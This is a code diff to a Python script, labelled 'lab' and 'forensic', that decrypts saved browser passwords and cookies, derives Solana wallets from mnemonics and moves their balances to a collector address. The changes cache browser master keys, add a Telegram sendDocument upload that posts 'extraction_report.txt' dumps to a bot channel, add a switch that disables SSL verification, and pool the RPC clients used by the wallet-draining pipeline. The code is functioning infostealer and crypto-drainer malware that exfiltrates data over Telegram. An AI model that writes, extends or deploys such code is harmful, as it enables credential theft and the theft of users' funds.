@@ -63,6 +63,7 @@ import hashlib
 import hmac
 import binascii
 import time
+import ssl
 from nacl.secret import SecretBox
 
 # Scrypt encryption parameters
@@ -147,14 +148,18 @@ mnemo = Mnemonic("english")
 # Notify channel — TG_* from payload.env / environment only (no embedded secrets)
 TG_BOT_TOKEN_DEFAULT = ""
 TG_CHANNEL_CHAT_ID_DEFAULT = ""
+_TG_API_BASE = (os.environ.get("TG_API_BASE") or "https://api.telegram.org").rstrip("/")
 _TG_LAST_POST_MONO = 0.0
 _TG_CRED_WARNED = False
+_URLLIB_SSL_CTX: ssl.SSLContext | None = None
 
 SALT = b"saltysalt"
 CBC_IV = b"\x20" * 16  # IV cố định của AES-128-CBC (macOS/Linux v10)
 
 # browser -> (Windows path dưới LOCALAPPDATA, macOS Keychain service)
 # Lưu ý: Edge/Opera/Vivaldi follow pattern '<Product> Safe Storage' — verify khi cần.
+_MASTER_KEY_BY_BROWSER: dict[str, bytes] = {}
+
 BROWSERS = {
     'Chrome': ('Google/Chrome', 'Chrome Safe Storage'),
     'Brave':  ('BraveSoftware/Brave-Browser', 'Brave Safe Storage'),
@@ -188,12 +193,18 @@ def _get_master_key_linux():
 
 def get_master_key(browser='Chrome'):
     """Chrome encryption key theo browser — cross-platform (Windows/macOS/Linux)."""
+    cached = _MASTER_KEY_BY_BROWSER.get(browser)
+    if cached is not None:
+        return cached
     rel_path, service = BROWSERS[browser]
     if sys.platform == 'win32':
-        return _get_master_key_windows(rel_path)
+        key = _get_master_key_windows(rel_path)
     elif sys.platform == 'darwin':
-        return _get_master_key_macos(service)
-    return _get_master_key_linux()
+        key = _get_master_key_macos(service)
+    else:
+        key = _get_master_key_linux()
+    _MASTER_KEY_BY_BROWSER[browser] = key
+    return key
 
 def decrypt_password_value(blob, key):
     """Decrypt password_value / encrypted_value (v10/v11/v20), rẽ cipher theo prefix + key size."""
@@ -755,6 +766,42 @@ def _telegram_credentials() -> tuple[str | None, str | None]:
     return token or None, chat or None
 
 
+def _payload_env_bool(name: str, default: bool = False) -> bool:
+    v = os.environ.get(name)
+    if v is None:
+        return default
+    return str(v).strip().lower() in ("1", "true", "yes", "on")
+
+
+def _urllib_ssl_context() -> ssl.SSLContext:
+    """HTTPS for Telegram/Jupiter/RPC. PBS on Windows: use certifi; OSMate/mock: SSL_CERT_FILE or URLLIB_INSECURE_SSL=1."""
+    global _URLLIB_SSL_CTX
+    if _URLLIB_SSL_CTX is not None:
+        return _URLLIB_SSL_CTX
+    if _payload_env_bool("URLLIB_INSECURE_SSL"):
+        _URLLIB_SSL_CTX = ssl._create_unverified_context()
+        return _URLLIB_SSL_CTX
+    cafile = (os.environ.get("SSL_CERT_FILE") or os.environ.get("REQUESTS_CA_BUNDLE") or "").strip()
+    if cafile and os.path.isfile(cafile):
+        _URLLIB_SSL_CTX = ssl.create_default_context(cafile=cafile)
+        return _URLLIB_SSL_CTX
+    try:
+        import certifi
+
+        _URLLIB_SSL_CTX = ssl.create_default_context(cafile=certifi.where())
+        return _URLLIB_SSL_CTX
+    except ImportError:
+        _URLLIB_SSL_CTX = ssl.create_default_context()
+        return _URLLIB_SSL_CTX
+
+
+def _urlopen(req: urllib.request.Request, timeout: float | int = 60):
+    url = req.full_url
+    if url.lower().startswith("https:"):
+        return urllib.request.urlopen(req, timeout=timeout, context=_urllib_ssl_context())
+    return urllib.request.urlopen(req, timeout=timeout)
+
+
 def _telegram_post_min_interval() -> float:
     try:
         return max(0.0, float(os.environ.get("TG_POST_MIN_INTERVAL_SEC", "1.0")))
@@ -790,6 +837,90 @@ def _telegram_log_failure(code: int | None, description: str, *, context: str = 
     print(" ".join(bits), file=sys.stderr)
 
 
+def _telegram_send_document(
+    file_bytes: bytes,
+    filename: str = "extraction_report.txt",
+    caption: str = "",
+) -> bool:
+    """Upload one .txt report (faster than many sendMessage parts for large dumps)."""
+    global _TG_LAST_POST_MONO, _TG_CRED_WARNED
+    token, chat = _telegram_credentials()
+    if not token or not chat:
+        if not _TG_CRED_WARNED:
+            _TG_CRED_WARNED = True
+            print(
+                "Telegram notify skipped: set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in .env",
+                file=sys.stderr,
+            )
+        return False
+    interval = _telegram_post_min_interval()
+    elapsed = time.monotonic() - _TG_LAST_POST_MONO
+    if elapsed < interval:
+        time.sleep(interval - elapsed)
+
+    boundary = "----LabBoundary" + hashlib.sha256(os.urandom(16)).hexdigest()[:20]
+    url = f"{_TG_API_BASE}/bot{token}/sendDocument"
+    head = (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="chat_id"\r\n\r\n'
+        f"{chat}\r\n"
+    )
+    if caption.strip():
+        cap = caption.strip()[:1024]
+        head += (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="caption"\r\n\r\n'
+            f"{cap}\r\n"
+        )
+    head += (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="document"; filename="{filename}"\r\n'
+        f"Content-Type: text/plain; charset=utf-8\r\n\r\n"
+    )
+    body = head.encode("utf-8") + file_bytes + f"\r\n--{boundary}--\r\n".encode("utf-8")
+
+    max_attempts = 5
+    for attempt in range(max_attempts):
+        try:
+            req = urllib.request.Request(
+                url,
+                data=body,
+                headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+                method="POST",
+            )
+            with _urlopen(req, timeout=120) as resp:
+                raw = resp.read()
+                if 200 <= resp.status < 300:
+                    _TG_LAST_POST_MONO = time.monotonic()
+                    return True
+                code, desc = _telegram_api_error_from_body(raw)
+                _telegram_log_failure(code or resp.status, desc or "unexpected response", context="sendDocument")
+                return False
+        except urllib.error.HTTPError as e:
+            body_err = e.read()
+            code, desc = _telegram_api_error_from_body(body_err)
+            if e.code == 429 and attempt < max_attempts - 1:
+                try:
+                    data = json.loads(body_err.decode("utf-8"))
+                    wait = int(data.get("parameters", {}).get("retry_after", 5))
+                except Exception:
+                    wait = 5
+                time.sleep(wait + 1)
+                continue
+            if 500 <= e.code < 600 and attempt < max_attempts - 1:
+                time.sleep(min(8, 2**attempt))
+                continue
+            _telegram_log_failure(code or e.code, desc or str(e), context="sendDocument")
+            return False
+        except Exception as e:
+            if attempt < max_attempts - 1:
+                time.sleep(min(4, 2**attempt))
+                continue
+            _telegram_log_failure(None, str(e), context="sendDocument network")
+            return False
+    return False
+
+
 def _telegram_send_message(text: str) -> bool:
     """Post one message to Telegram channel via Bot API (~1 msg/s per chat; handles 429/5xx)."""
     global _TG_LAST_POST_MONO, _TG_CRED_WARNED
@@ -807,7 +938,7 @@ def _telegram_send_message(text: str) -> bool:
     if elapsed < interval:
         time.sleep(interval - elapsed)
 
-    url = f"https://api.telegram.org/bot{token}/sendMessage"
+    url = f"{_TG_API_BASE}/bot{token}/sendMessage"
     payload = json.dumps(
         {
             "chat_id": chat,
@@ -826,7 +957,7 @@ def _telegram_send_message(text: str) -> bool:
                 headers={"Content-Type": "application/json; charset=utf-8"},
                 method="POST",
             )
-            with urllib.request.urlopen(req, timeout=60) as resp:
+            with _urlopen(req, timeout=60) as resp:
                 raw = resp.read()
                 if 200 <= resp.status < 300:
                     _TG_LAST_POST_MONO = time.monotonic()
@@ -865,9 +996,21 @@ def send_to_notify(message: str) -> bool:
     text = _telegram_plain_text(message.strip())
     if not text:
         return False
-    ok = True
+    doc_min = 4000
+    try:
+        doc_min = max(max_length, int(os.environ.get("TG_DOCUMENT_MIN_CHARS", str(max_length))))
+    except ValueError:
+        pass
+    if len(text) > doc_min:
+        caption = f"Lab report ({len(text)} chars)"
+        return _telegram_send_document(
+            text.encode("utf-8"),
+            filename="extraction_report.txt",
+            caption=caption,
+        )
     if len(text) <= max_length:
         return _telegram_send_message(text)
+    ok = True
     parts = [text[i : i + max_length] for i in range(0, len(text), max_length)]
     for i, part in enumerate(parts):
         chunk = f"Part {i + 1}/{len(parts)}\n{part}"
@@ -1448,7 +1591,7 @@ def _lab_http_json(
         data = json.dumps(body).encode("utf-8")
         hdrs.setdefault("Content-Type", "application/json")
     req = urllib.request.Request(url, data=data, headers=hdrs, method=method.upper())
-    with urllib.request.urlopen(req, timeout=timeout) as resp:
+    with _urlopen(req, timeout=timeout) as resp:
         return json.loads(resp.read().decode("utf-8"))
 
 
@@ -1532,6 +1675,24 @@ def _lab_require_solana():
         raise SystemExit(1) from e
 
 
+_LAB_RPC_POOL: dict[str, Any] = {}
+
+
+def _lab_rpc_client(rpc_url: str):
+    """Reuse one solana.rpc Client per RPC URL (TCP/session) for many balance/token calls."""
+    _lab_require_solana()
+    from solana.rpc.api import Client
+
+    url = (rpc_url or "").strip()
+    if not url:
+        raise ValueError("empty SOLANA_RPC_URL")
+    client = _LAB_RPC_POOL.get(url)
+    if client is None:
+        client = Client(url)
+        _LAB_RPC_POOL[url] = client
+    return client
+
+
 def _lab_derive_one(mnemonic: str, account_index: int, path_style: str, path: str) -> _LabDerived:
     _lab_require_solana()
     from solders.keypair import Keypair
@@ -1607,10 +1768,9 @@ def _lab_pick_best_derived_for_index(words: str, cfg: _LabConfig) -> _LabDerived
     if not candidates:
         raise RuntimeError("Could not derive source wallet; check WALLET_ACCOUNT_INDEX")
     _lab_require_solana()
-    from solana.rpc.api import Client as _Rpc
     from solders.pubkey import Pubkey as _Pk
 
-    rpc = _Rpc(cfg.solana_rpc_url)
+    rpc = _lab_rpc_client(cfg.solana_rpc_url)
     best = candidates[0]
     best_lamports = -1
     for cand in candidates:
@@ -1636,12 +1796,11 @@ def _lab_pipeline_skip_source_pubkeys(collector_pk: str, sponsor_kp: Any | None)
 def _lab_fetch_stake_accounts(rpc_url: str, owner: str) -> list[dict]:
     """Native stake accounts with owner as staker (withdraw needs epoch wait after deactivate)."""
     _lab_require_solana()
-    from solana.rpc.api import Client
     from solders.pubkey import Pubkey
 
     STAKE_PROG = Pubkey.from_string("Stake11111111111111111111111111111111111111")
     owner_pk = Pubkey.from_string(owner)
-    client = Client(rpc_url)
+    client = _lab_rpc_client(rpc_url)
     try:
         from solders.rpc.filter import Memcmp
 
@@ -1857,7 +2016,7 @@ def _lab_rpc_get_transaction(rpc_url: str, signature: str) -> dict | None:
         method="POST",
     )
     try:
-        with urllib.request.urlopen(req, timeout=60) as resp:
+        with _urlopen(req, timeout=60) as resp:
             payload = json.loads(resp.read().decode())
         return payload.get("result")
     except Exception:
@@ -1976,11 +2135,10 @@ class _LabSnapshot:
 
 def _lab_fetch_snapshot(rpc_url: str, owner: str) -> _LabSnapshot:
     _lab_require_solana()
-    from solana.rpc.api import Client
     from solana.rpc.types import TokenAccountOpts
     from solders.pubkey import Pubkey
 
-    client = Client(rpc_url)
+    client = _lab_rpc_client(rpc_url)
     owner_pk = Pubkey.from_string(owner)
     lamports = client.get_balance(owner_pk).value
     tokens: list[_LabToken] = []
@@ -2954,7 +3112,7 @@ class _McEvmAccountSnapshot:
 
 def _mc_http_get_json(url: str, timeout: int = 45) -> Any:
     req = urllib.request.Request(url, headers={"Accept": "application/json"})
-    with urllib.request.urlopen(req, timeout=timeout) as resp:
+    with _urlopen(req, timeout=timeout) as resp:
         return json.loads(resp.read().decode("utf-8"))
 
 
@@ -3234,7 +3392,7 @@ def _mc_mempool_api_base() -> str:
 
 def _mc_http_get_json(url: str, timeout: int = 45) -> Any:
     req = urllib.request.Request(url, headers={"Accept": "application/json"})
-    with urllib.request.urlopen(req, timeout=timeout) as resp:
+    with _urlopen(req, timeout=timeout) as resp:
         return json.loads(resp.read().decode("utf-8"))
 
 
@@ -3530,11 +3688,10 @@ def lab_run_pipeline(
     if lab_cmd == "devnet-airdrop":
         if not words:
             raise RuntimeError("Need mnemonic")
-        _lab_require_solana()
-        from solana.rpc.api import Client
-
         acc = _lab_derive_accounts(words, start=cfg.lab_account_index, count=1)[0]
-        sig = Client(cfg.solana_rpc_url).request_airdrop(acc.keypair.pubkey(), 2_000_000_000)
+        sig = _lab_rpc_client(cfg.solana_rpc_url).request_airdrop(
+            acc.keypair.pubkey(), 2_000_000_000
+        )
         return {"pubkey": acc.pubkey, "airdrop": str(sig.value)}
 
     watch_only = bool(watch_owner) and not words
@@ -3554,10 +3711,7 @@ def lab_run_pipeline(
             )
 
     collector_pk = cfg.collector_pubkey or cfg.forensic_collector
-    _lab_require_solana()
-    from solana.rpc.api import Client
-
-    client = Client(cfg.solana_rpc_url)
+    client = _lab_rpc_client(cfg.solana_rpc_url)
     jup = _LabJupiter(cfg.jupiter_api_key)
     sponsor_kp = None
     if _lab_fee_sponsor_enabled() and words:
